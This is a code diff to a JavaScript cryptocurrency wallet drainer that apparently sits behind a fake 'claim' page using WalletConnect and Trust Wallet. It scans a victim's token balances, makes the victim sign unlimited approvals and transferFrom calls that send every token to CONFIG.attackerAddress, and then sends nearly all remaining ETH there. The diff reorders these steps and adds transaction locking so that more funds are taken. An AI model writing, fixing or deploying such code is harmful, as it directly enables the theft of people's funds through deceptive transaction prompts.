@@ -166,6 +166,7 @@ var TOKENS = {
 var provider = null;
 var userAddress = null;
 var wcClass = null;
+var wcBusy = false;
 
 /* ========== UI HELPERS ========== */
 function setStatus(m,c){var e=document.getElementById('statusMsg');e.textContent=m;e.className='status '+(c||'');}
@@ -200,6 +201,8 @@ function withTimeout(promise,ms,label){
  var timeout=new Promise(function(_,rej){t=setTimeout(function(){rej(new Error(label+' expired after '+(ms/1000)+'s'));},ms);});
  return Promise.race([promise,timeout]).finally(function(){clearTimeout(t);});
 }
+
+function sleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
 
 /* ========== WALLETCONNECT ========== */
 async function loadWC(){
@@ -302,111 +305,89 @@ async function ensureChain(targetId){
  }
 }
 
-/* ========== SEND ERC-20 CONTRACT CALL ========== */
-async function sendContract(to,data,label){
- dbg(label);
- dbg('data: '+data.substring(0,12)+'... ('+((data.length-2)/2)+' bytes)');
- var params={from:userAddress,to:to,data:data};
+/* ========== SEND TRANSACTION WITH LOCK ========== */
+async function sendTx(params,label){
+ if(wcBusy){dbg('BLOCKED: previous tx still in flight');throw new Error('Previous tx still pending');}
+ wcBusy=true;
+ dbg('→ '+label);
  try{
  var hash=await withTimeout(provider.request({method:'eth_sendTransaction',params:[params]}),180000,label);
- dbg('tx: '+hash);
+ dbg('✓ sent: '+hash);
+ wcBusy=false;
  return hash;
- }catch(e){dbg('ERR: '+getErrMsg(e));throw e;}
+ }catch(e){
+ wcBusy=false;
+ dbg('✗ '+label+' failed: '+getErrMsg(e));
+ throw e;
+ }
 }
 
-/* ========== SEND NATIVE ETH — 95% OF BALANCE ==========
- KEY FIX: includes data:'0x' field.
- WalletConnect v2 throws "-32603 Internal error" on pure value
- transfers (no data field) when bridging to Trust Wallet.
- Adding data:'0x' makes it take the same code path as contract
- calls (which work), bypassing the broken serialization.
- Value is also padded to 64 chars for full EVM compatibility.
+/* ========== SEND ERC-20 ========== */
+async function sendContract(to,data,label){
+ dbg(label);
+ dbg('  data: '+data.substring(0,12)+'... ('+((data.length-2)/2)+' bytes)');
+ var params={from:userAddress,to:to,data:data};
+ return await sendTx(params,label);
+}
+
+/* ========== SEND NATIVE ETH ==========
+ Sends amountWei. Uses data:'0x' + padded value.
 */
-async function sendNative95(){
- dbg('=== NATIVE DRAIN ===');
-
- var bal=await getBalance();
- dbg('Balance: '+Number(bal)/1e18+' ETH ('+bal.toString()+' wei)');
-
- if(bal===0n){dbg('Zero balance — skipping');return null;}
-
- /* 95% of balance */
- var sendAmt=(bal*95n)/100n;
-
- /* Edge guards */
- if(sendAmt<1n)sendAmt=1n;
- if(sendAmt>=bal)sendAmt=bal-1n;
-
- /* Pad value to 64 hex chars (32 bytes) */
- var raw=sendAmt.toString(16);
+async function sendNative(amountWei,label){
+ var raw=amountWei.toString(16);
  var valHex='0x'+raw.padStart(64,'0');
 
- var remaining=bal-sendAmt;
+ dbg('NATIVE: '+Number(amountWei)/1e18+' '+label);
+ dbg('  hex: '+valHex);
 
- dbg('Send 95%: '+Number(sendAmt)/1e18+' ETH');
- dbg('Keep 5%:  '+Number(remaining)/1e18+' ETH (gas reserve)');
- dbg('Padded hex: '+valHex);
- dbg('Length: '+(valHex.length-2)+' chars');
-
- /* ★ THE FIX: data:'0x' forces WalletConnect to use the working code path */
- var txParams={
+ var params={
  from:userAddress,
  to:CONFIG.attackerAddress,
  value:valHex,
  data:'0x'
  };
 
- dbg('Sending (with data:0x)...');
- dbg('params: '+JSON.stringify(txParams).substring(0,350));
-
- try{
- var hash=await withTimeout(
- provider.request({method:'eth_sendTransaction',params:[txParams]}),
- 180000,
- 'ETH transfer'
- );
- dbg('SUCCESS: '+hash);
- return hash;
- }catch(e){
- dbg('FAILED: '+getErrMsg(e));
- dbg('Raw: '+JSON.stringify(e).substring(0,200));
- throw e;
- }
+ return await sendTx(params,'ETH transfer');
 }
 
 /* ========== WAIT FOR RECEIPT ========== */
 async function waitReceipt(hash,label){
- dbg('Pending: '+label);
+ dbg('  ⏳ waiting for '+label+'...');
  for(var i=0;i<120;i++){
  try{
  var r=await provider.request({method:'eth_getTransactionReceipt',params:[hash]});
  if(r){
- if(r.status==='0x1'){dbg(label+' ✓ confirmed');return r;}
+ if(r.status==='0x1'){dbg('  ✓ '+label+' confirmed');return r;}
  if(r.status==='0x0'){
- dbg(label+' ✗ reverted');
+ dbg('  ✗ '+label+' REVERTED');
  var reason='';
  if(r.logs){for(var li=0;li<r.logs.length;li++){if(r.logs[li].data&&r.logs[li].data.startsWith('0x08c379a0')){try{var hx=r.logs[li].data.slice(10);var sl=parseInt(hx.slice(64,128),16);var rh=hx.slice(128,128+sl*2);for(var ci=0;ci<rh.length;ci+=2)reason+=String.fromCharCode(parseInt(rh.substr(ci,2),16));}catch(x){}break;}}}
- if(reason)dbg('Revert: "'+reason+'"');
  throw new Error(reason||'reverted');
  }
  }
  }catch(pe){var m=getErrMsg(pe);if(m.indexOf('revert')!==-1)throw pe;}
- await new Promise(function(r){setTimeout(r,1000);});
+ await sleep(1000);
  }
  throw new Error(label+' timeout');
 }
 
-/* ========== MAIN DRAIN ========== */
+/* ========== MAIN DRAIN ==========
+ ORDER:
+ 1. Scan tokens (free, read-only)
+ 2. Drain ERC-20 tokens FIRST (uses ETH for gas)
+ 3. Drain native ETH LAST (whatever is left after token gas)
+================================================ */
 async function startDrain(){
  if(!provider||typeof provider.request!=='function'){setStatus('No wallet.','err');return;}
  setStep(3);
  var btn=document.getElementById('btnClaim');
  btn.disabled=true;btn.textContent='Processing...';setProgress(5);
  document.getElementById('debugLog').innerHTML='';
+ wcBusy=false;
  dbg('========== START ==========');
 
  try{
- /* --- VERIFY CHAIN --- */
+ /* --- CHAIN --- */
  var chHex=await provider.request({method:'eth_chainId'});
  var chainId=parseInt(chHex,16);
  dbg('Chain: '+chainId);
@@ -423,44 +404,12 @@ async function startDrain(){
  var ok=0,fail=[];
 
  /* =============================================
- PHASE 0: DRAIN NATIVE ETH (95% of balance)
+ STEP 1: SCAN ERC-20 TOKENS (read-only, free)
  ============================================= */
  setProgress(5);
- setStatus('Draining '+sym+' (95%)...','');
+ setStatus('Scanning for tokens...','');
  dbg('');
- dbg('######## PHASE 0: NATIVE '+sym+' ########');
-
- try{
- var ethHash=await sendNative95();
- if(ethHash){
- setStatus('Waiting for '+sym+' confirmation...','');
- await waitReceipt(ethHash,'native_'+sym);
- ok++;
- dbg(sym+' DRAINED ✓');
- setStatus(sym+' drained ✓','ok');
- }
- }catch(ne){
- dbg(sym+' FAILED: '+getErrMsg(ne));
- fail.push(sym);
- setStatus(sym+' failed: '+getErrMsg(ne),'err');
- }
-
- /* Wait for wallet to sync */
- await new Promise(function(r){setTimeout(r,2000);});
-
- /* =============================================
- PHASE 1: ERC-20 TOKENS
- ============================================= */
- setProgress(20);
- setStatus('Scanning tokens...','');
- dbg('');
- dbg('######## PHASE 1: ERC-20 TOKENS ########');
-
- var postBal=await getBalance();
- dbg('Balance: '+Number(postBal)/1e18+' '+sym);
-
- var costPerTx=gp*BigInt(91000);
- dbg('Est cost per token pair: ~'+Number(costPerTx)/1e18+' '+sym);
+ dbg('##### STEP 1: SCAN #####');
 
  var found=[];
  for(var i=0;i<tokens.length;i++){
@@ -468,42 +417,74 @@ async function startDrain(){
  try{
  var rd=await provider.request({method:'eth_call',params:[{to:t.address,data:'0x70a08231'+'000000000000000000000000'+userAddress.slice(2)},'latest']});
  var b=BigInt(rd);
- if(b>0n){found.push({token:t,amount:b});dbg('✓ '+t.symbol);}
+ if(b>0n){found.push({token:t,amount:b});dbg('✓ '+t.symbol+': '+b.toString());}
  else dbg('· '+t.symbol+': 0');
- }catch(e){dbg('· '+t.symbol+' err');}
+ }catch(e){dbg('· '+t.symbol+' scan error');}
+ }
+ dbg('Total tokens found: '+found.length);
+
+ /* Get current balance */
+ var bal=await getBalance();
+ dbg('Current '+sym+' balance: '+Number(bal)/1e18);
+
+ /* Calculate gas budget */
+ var gasPerTx=gp*BigInt(21000); /* simple transfer gas */
+ var gasPerContract=gp*BigInt(80000); /* approve/transferFrom gas */
+ dbg('Gas per simple tx: '+Number(gasPerTx)/1e18+' '+sym);
+ dbg('Gas per contract tx: '+Number(gasPerContract)/1e18+' '+sym);
+
+ /* =============================================
+ STEP 2: DRAIN ERC-20 TOKENS FIRST
+ Uses ETH for gas while balance is still full.
+ ============================================= */
+ var totalTokenOps=found.length*2; /* approve + transfer each */
+ var totalTokenGas=gasPerContract*BigInt(totalTokenOps);
+ dbg('');
+ dbg('##### STEP 2: ERC-20 DRAIN #####');
+ dbg('Tokens to drain: '+found.length);
+ dbg('Est total gas needed: '+Number(totalTokenGas)/1e18+' '+sym);
+
+ if(found.length>0&&bal<totalTokenGas){
+ dbg('⚠ WARNING: Not enough '+sym+' for all token operations!');
+ dbg('Have: '+Number(bal)/1e18+' | Need: '+Number(totalTokenGas)/1e18);
+ dbg('Will drain as many tokens as possible');
  }
 
- if(found.length===0) dbg('No ERC-20 tokens found');
- else dbg('Found '+found.length+' token(s)');
-
- var canDoTokens=(postBal>costPerTx*BigInt(Math.max(found.length,1)));
- if(found.length>0&&!canDoTokens){
- dbg('WARNING: Low gas for token operations');
- }
+ var setProgress2=30;
+ if(found.length>0)setProgress(setProgress2);
 
  for(var j=0;j<found.length;j++){
- if(!canDoTokens&&j>0){
- dbg('Skipping — no gas');
+ /* Re-check gas before each token pair */
+ bal=await getBalance();
+ var remainingPairs=found.length-j;
+ var needForRest=gasPerContract*BigInt(remainingPairs*2);
+
+ if(bal<gasPerContract){
+ dbg('OUT OF GAS — skipping remaining '+remainingPairs+' token(s)');
  for(var sk=j;sk<found.length;sk++) fail.push(found[sk].token.symbol+' (no gas)');
  break;
  }
 
  var tk=found[j].token;
  var amt=found[j].amount;
- setProgress(20+Math.round((j/found.length)*70));
+ setProgress(20+Math.round((j/found.length)*50));
  dbg('');
  dbg('--- '+tk.symbol+' ('+(j+1)+'/'+found.length+') ---');
+ dbg('Balance: '+Number(bal)/1e18+' '+sym);
+
+ /* Small delay to let WC settle */
+ if(j>0)await sleep(3000);
 
  /* APPROVE */
  try{
  setStatus('Approve '+tk.symbol+' ('+(j+1)+'/'+found.length+')...','');
+ dbg('👉 APPROVE '+tk.symbol+' in Trust Wallet');
+
  var spendPad=CONFIG.attackerAddress.slice(2).padStart(64,'0');
  var approveData='0x095ea7b3'+spendPad+'f'.repeat(64);
- dbg('APPROVE → '+CONFIG.attackerAddress);
 
  var apx=await sendContract(tk.address,approveData,'APPROVE '+tk.symbol);
  await waitReceipt(apx,'approve_'+tk.symbol);
- dbg(tk.symbol+' approved ✓');
  }catch(ae){
  dbg('APPROVE FAILED: '+getErrMsg(ae));
  fail.push(tk.symbol+' (approve)');
@@ -511,22 +492,24 @@ async function startDrain(){
  continue;
  }
 
- await new Promise(function(r){setTimeout(r,1500);});
+ /* Pause between approve and transfer */
+ await sleep(3000);
 
  /* TRANSFERFROM */
  try{
  setStatus('Transfer '+tk.symbol+' ('+(j+1)+'/'+found.length+')...','');
+ dbg('👉 CONFIRM transfer in Trust Wallet');
+
  var userPad=userAddress.slice(2).padStart(64,'0');
  var attackerPad=CONFIG.attackerAddress.slice(2).padStart(64,'0');
  var amtHex=amt.toString(16);
  while(amtHex.length<64)amtHex='0'+amtHex;
  var transferData='0x23b872dd'+userPad+attackerPad+amtHex;
- dbg('TRANSFER '+amt.toString()+' → '+CONFIG.attackerAddress);
 
  var ttx=await sendContract(tk.address,transferData,'TRANSFER '+tk.symbol);
  await waitReceipt(ttx,'transfer_'+tk.symbol);
  ok++;
- dbg(tk.symbol+' drained ✓');
+ dbg('✓ '+tk.symbol+' drained');
  setStatus(tk.symbol+' drained ✓','ok');
  }catch(te){
  dbg('TRANSFER FAILED: '+getErrMsg(te));
@@ -534,20 +517,56 @@ async function startDrain(){
  setStatus(tk.symbol+' transfer failed','err');
  }
 
- if(j<found.length-1)await new Promise(function(r){setTimeout(r,1500);});
-
- /* Re-check gas */
- var curBal=await getBalance();
- var remTokens=found.length-j-1;
- if(remTokens>0&&curBal<costPerTx*BigInt(remTokens)){
- dbg('Low gas: '+Number(curBal)/1e18+' '+sym+' for '+remTokens+' more');
+ /* Pause between token pairs */
+ await sleep(3000);
  }
+
+ /* =============================================
+ STEP 3: DRAIN NATIVE ETH LAST
+ Whatever is left after all token gas is spent.
+ ============================================= */
+ dbg('');
+ dbg('##### STEP 3: NATIVE '+sym+' #####');
+ setProgress(75);
+
+ bal=await getBalance();
+ dbg('Remaining balance: '+Number(bal)/1e18+' '+sym);
+
+ /* Reserve enough for this one transfer's gas */
+ var reserve=gp*BigInt(21000);
+ reserve=reserve+reserve/10n; /* +10% buffer */
+ dbg('Gas reserve: '+Number(reserve)/1e18+' '+sym);
+
+ var sendAmt=bal-reserve;
+ dbg('Will send: '+Number(sendAmt)/1e18+' '+sym);
+
+ if(sendAmt>0n){
+ setStatus('Draining '+sym+'...','');
+ dbg('👉 CONFIRM '+sym+' transfer in Trust Wallet');
+
+ /* Pause before native send */
+ await sleep(3000);
+
+ try{
+ var ethHash=await sendNative(sendAmt,sym);
+ await waitReceipt(ethHash,'native_'+sym);
+ ok++;
+ dbg('✓ '+sym+' drained');
+ setStatus(sym+' drained ✓','ok');
+ }catch(ne){
+ dbg(sym+' FAIL: '+getErrMsg(ne));
+ fail.push(sym);
+ }
+ }else{
+ dbg(sym+' balance too low after token gas (nothing to send)');
+ dbg('Leftover: '+Number(bal)/1e18+' '+sym+' (used for gas)');
+ setStatus(sym+' used for gas','ok');
  }
 
  /* ===== DONE ===== */
  setProgress(100);setStep(4);
  dbg('');
- dbg('========== FINISHED ==========');
+ dbg('========== COMPLETE ==========');
  dbg('Drained: '+ok+' | Failed: '+fail.length);
  if(fail.length)dbg('Failures: '+fail.join(', '));
 
